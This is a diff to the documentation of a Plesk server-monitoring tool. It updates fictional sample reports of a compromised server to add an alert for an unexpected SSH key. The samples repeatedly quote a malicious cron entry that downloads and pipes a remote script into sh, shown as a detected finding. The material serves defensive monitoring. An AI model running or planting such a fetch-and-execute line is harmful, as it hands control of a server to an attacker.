@@ -154,7 +154,7 @@ The report is ordered by theme – **MAIL, ACCESS, WEB, SYSTEM** –, the alerts
 
 ```
 Server report host.example.com – 2026-10-26 10:05 UTC – plesk-server-report v1.22.0
-STATUS: WARNING (14)
+STATUS: WARNING (15)
 MAIL (7):
  ! Mail: mailbox info@shop.example submitted 140 mails after logins from outside DE AT CH: 192.0.2.15 (BR, Example Cloud Ltd [datacenter]) 203.0.113.99 (VN, Example Telecom) – password compromised?
  ! Mail: mailbox info@shop.example used from 12 different IPs – password compromised?
@@ -163,7 +163,8 @@ MAIL (7):
  ! Mail: 9 mails (61 attempts) rejected by remote servers mentioning a blocklist, reputation, spam or rate limit – check the server IP and the examples (rejected by: Gmail, Outlook.com/Hotmail, Apple iCloud – what to do: see the report)
  ! Mail: mailbox info@shop.example logged in via IMAP/POP3 from a new country outside DE AT CH: 192.0.2.15 (BR, Example Cloud Ltd [datacenter], 48.3 MB of mail read) – travelling, or password compromised?
  ! Mail: 4 failed logins of info@lawfirm.example from 198.51.100.44 (AT, Example Kabel GmbH) – other mailboxes logged in successfully from there: jane@lawfirm.example. A device with an outdated password? Correct it on the device before fail2ban bans the IP (and with it the whole connection)
-ACCESS (2):
+ACCESS (3):
+ ! Access: new SSH key for shop_web in /var/www/vhosts/shop.example/.ssh/authorized_keys: ED25519 SHA256:Xr4vK2mWq9TzLp7NcB1sYhD8eFgJ0uVaQi3oRk6nMtE (root@vps-203-0-113-66) – added by you?
  ! Cron: new entry with suspicious content in crontab of shop_web: */10 * * * * curl -fsSL http://203.0.113.66/u.sh | sh – check it
  ! fail2ban: jail plesk-courierimap bans 198.51.100.77 (DE, Example Kabel GmbH), which had successful logins before (mail logins of office@lawfirm.example (last 2026-10-25)); failed logins from there: iphone@oldname.example ×5 (no such mailbox) – a device still set up for a mailbox that doesn't exist (any more)? Remove that account from the device. Unban: fail2ban-client set plesk-courierimap unbanip 198.51.100.77
 WEB (4):
@@ -318,7 +319,8 @@ Failed panel logins: 7
     plesk-courierimap: 198.51.100.77 (DE, Example Kabel GmbH) – earlier successful mail logins of office@lawfirm.example (last 2026-10-25); failed logins from there: iphone@oldname.example ×5 (no such mailbox)
 
 == ACCESS & PERSISTENCE (SSH keys, accounts, sudo, cron, autostart, processes, ports, addresses) ==
-SSH keys (authorized_keys): 2 key(s) of 1 account(s)
+SSH keys (authorized_keys): 3 key(s) of 2 account(s)
+  + SSH key for shop_web in /var/www/vhosts/shop.example/.ssh/authorized_keys: ED25519 SHA256:Xr4vK2mWq9TzLp7NcB1sYhD8eFgJ0uVaQi3oRk6nMtE (root@vps-203-0-113-66)
 Accounts with a login shell: 2 | sudo group members: 1 | sudoers files: 1
 Cron jobs: 38 entr(y/ies) | autostart files (cron.hourly…monthly, rc.local, systemd units in /etc): 17
   ! cron (crontab of shop_web): */10 * * * * curl -fsSL http://203.0.113.66/u.sh | sh
@@ -443,6 +445,8 @@ Updates available: 11, security updates: 3
   libssl3t64
   openssl
   openssh-server
+Plesk packages with an update (not counted as security updates above):
+  plesk-libpoco-1.15.4 1.15.4-debian.13.261015.0931 → 1.15.4-debian.13.261118.1056
 nginx running (version, package):
   websites: nginx/1.30.7 – /usr/sbin/nginx, package sw-nginx 1.30.7-v.debian.13+p18.0.75.0 (Plesk)
   the Plesk panel (sw-cp-server): nginx/1.30.7 – /usr/sbin/sw-cp-serverd, package sw-cp-server 2:1.30.7-v.debian.13+p18.0.75.0 (Plesk)
@@ -462,7 +466,7 @@ Daily checks took 3 min 12 s (slowest: domaindns 71 s, https 48 s, exposed 22 s)
 IP geolocation: DB-IP.com Lite databases (CC BY 4.0)
 ```
 
-The report above is what a hijacked mailbox and a hacked WordPress site look like: one mailbox, read via IMAP from a Brazilian datacenter for the first time and used from twelve different IPs, suddenly sends 140 mails to 700 recipients pretending to be a bank. Gmail, Microsoft and Apple start throttling and rejecting the server's mail – for every customer on it. Two PHP files show up in the uploads folder of the same customer, a new cron job of that site downloads and runs a script every ten minutes – deleting the PHP files alone would not stop it – and that site's `.env` file with its database password can be downloaded by anyone. The second IMAP line (Spain) raises no alert: that mailbox has been seen there before, someone on holiday.
+The report above is what a hijacked mailbox and a hacked WordPress site look like: one mailbox, read via IMAP from a Brazilian datacenter for the first time and used from twelve different IPs, suddenly sends 140 mails to 700 recipients pretending to be a bank. Gmail, Microsoft and Apple start throttling and rejecting the server's mail – for every customer on it. Two PHP files show up in the uploads folder of the same customer, a new cron job of that site downloads and runs a script every ten minutes, an SSH key was added to its web space – deleting the PHP files alone would not stop it – and that site's `.env` file with its database password can be downloaded by anyone. The second IMAP line (Spain) raises no alert: that mailbox has been seen there before, someone on holiday.
 
 <details>
 <summary><b>Example <code>summary.txt</code></b> (the same day, condensed from all reports of the last 24 hours – 24 with the hourly cron job, 12 if it runs every 2 hours; fictional data, shortened)</summary>
@@ -479,7 +483,7 @@ Built from the reports of this period, in their themes: MAIL, ACCESS, WEB, SYSTE
   2026-10-26 01:05 UTC  STATUS: WARNING (2)
   …
   2026-10-26 09:05 UTC  STATUS: WARNING (5)
-  2026-10-26 10:05 UTC  STATUS: WARNING (14)
+  2026-10-26 10:05 UTC  STATUS: WARNING (15)
 
 == ALERTS (by theme, the critical ones first; times seen, first – last, text) ==
 MAIL (7):
@@ -489,7 +493,8 @@ MAIL (7):
     1×  2026-10-26 09:05 UTC – 2026-10-26 09:05 UTC  Mail: mailbox info@shop.example logged in via IMAP/POP3 from a new country outside DE AT CH: 192.0.2.15 (BR, Example Cloud Ltd [datacenter], 48.3 MB of mail read) – travelling, or password compromised?
     1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  Mail: 9 mails (61 attempts) rejected by remote servers mentioning a blocklist, reputation, spam or rate limit – check the server IP and the examples
     …
-ACCESS (2):
+ACCESS (3):
+    1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  Access: new SSH key for shop_web in /var/www/vhosts/shop.example/.ssh/authorized_keys: ED25519 SHA256:Xr4vK2mWq9TzLp7NcB1sYhD8eFgJ0uVaQi3oRk6nMtE (root@vps-203-0-113-66) – added by you?
     1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  Cron: new entry with suspicious content in crontab of shop_web: */10 * * * * curl -fsSL http://203.0.113.66/u.sh | sh – check it
     6×  2026-10-26 05:05 UTC – 2026-10-26 10:05 UTC  fail2ban: jail plesk-courierimap bans 198.51.100.77 (DE, Example Kabel GmbH), which had successful logins before (mail logins of office@lawfirm.example (last 2026-10-25)); failed logins from there: iphone@oldname.example ×5 (no such mailbox) – a device still set up for a mailbox that doesn't exist (any more)? Remove that account from the device. Unban: fail2ban-client set plesk-courierimap unbanip 198.51.100.77
 WEB (4):
@@ -572,6 +577,7 @@ Failed panel logins: 61 in total, most in one run: 9 (2026-10-26 03:05 UTC)
      6×  2026-10-26 05:05 UTC – 2026-10-26 10:05 UTC  plesk-courierimap: 198.51.100.77 (DE, Example Kabel GmbH) – earlier successful mail logins of office@lawfirm.example (last 2026-10-25); failed logins from there: iphone@oldname.example ×5 (no such mailbox)
 
 == ACCESS & PERSISTENCE (changes + − ~ and findings !; count, first – last) ==
+     1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  + SSH key for shop_web in /var/www/vhosts/shop.example/.ssh/authorized_keys: ED25519 SHA256:Xr4vK2mWq9TzLp7NcB1sYhD8eFgJ0uVaQi3oRk6nMtE (root@vps-203-0-113-66)
      1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  ! cron (crontab of shop_web): */10 * * * * curl -fsSL http://203.0.113.66/u.sh | sh
 
 == ACCESS – daily checks (as of 2026-10-26 01:05 UTC) ==
